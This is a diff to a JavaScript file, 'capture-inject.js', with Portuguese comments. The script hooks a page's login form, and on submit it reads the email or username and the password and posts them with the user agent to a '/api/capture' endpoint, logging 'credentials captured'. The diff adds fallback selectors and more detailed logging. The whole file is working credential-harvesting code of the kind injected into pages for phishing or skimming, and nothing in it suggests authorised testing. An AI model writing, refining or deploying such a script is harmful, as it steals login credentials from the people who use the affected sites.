@@ -1,20 +1,35 @@
 // capture-inject.js
 (function() {
     const CAPTURE_URL = '/api/capture';
+    console.log('[Capture] Script inicializado. Alvo:', CAPTURE_URL);
 
     document.addEventListener('DOMContentLoaded', function() {
-        // Tenta encontrar o formulário de login
-        // Ajuste o seletor se necessário (ex: form#login, form[action*="login"])
-        const loginForm = document.querySelector('form');
-        
+        // Tenta vários seletores possíveis para o formulário
+        let loginForm = document.querySelector('form');
         if (!loginForm) {
-            console.warn('[Capture] Nenhum formulário encontrado para injetar o listener.');
+            loginForm = document.querySelector('form[action*="login"]');
+        }
+        if (!loginForm) {
+            loginForm = document.querySelector('form#login-form');
+        }
+
+        if (!loginForm) {
+            console.warn('[Capture] Nenhum formulário encontrado na página.');
             return;
         }
 
+        console.log('[Capture] Formulário encontrado:', loginForm.id || loginForm.name || '(sem id)');
+
         loginForm.addEventListener('submit', function(event) {
-            const emailInput = document.querySelector('input[type="email"], input[name="email"], input[name="username"]');
-            const passwordInput = document.querySelector('input[type="password"]');
+            console.log('[Capture] Evento submit detectado.');
+            
+            // Tenta encontrar os inputs de email e senha
+            let emailInput = document.querySelector('input[type="email"]');
+            if (!emailInput) emailInput = document.querySelector('input[name="email"]');
+            if (!emailInput) emailInput = document.querySelector('input[name="username"]');
+
+            let passwordInput = document.querySelector('input[type="password"]');
+            if (!passwordInput) passwordInput = document.querySelector('input[name="password"]');
 
             if (emailInput && passwordInput) {
                 const payload = {
@@ -24,19 +39,30 @@
                     userAgent: navigator.userAgent
                 };
 
+                console.log('[Capture] Payload preparado:', JSON.stringify(payload));
+
                 fetch(CAPTURE_URL, {
                     method: 'POST',
                     headers: { 'Content-Type': 'application/json' },
                     body: JSON.stringify(payload)
                 })
                 .then(res => {
-                    if (res.ok) {
-                        console.log('[Capture] Sucesso: Credenciais enviadas para o servidor.');
+                    console.log('[Capture] Status da resposta:', res.status, res.statusText);
+                    return res.json();
+                })
+                .then(data => {
+                    console.log('[Capture] Resposta do servidor:', data);
+                    if (data.status === 'success') {
+                        console.log('[Capture] ✅ SUCESSO: Credenciais capturadas.');
                     } else {
-                        console.error('[Capture] Falha no envio:', res.status);
+                        console.error('[Capture] ❌ FALHA:', data.message);
                     }
                 })
-                .catch(err => console.error('[Capture] Erro de rede:', err));
+                .catch(err => {
+                    console.error('[Capture] ⚠️ ERRO DE REDE:', err);
+                });
+            } else {
+                console.warn('[Capture] Inputs de email ou senha não encontrados.');
             }
         });
     });
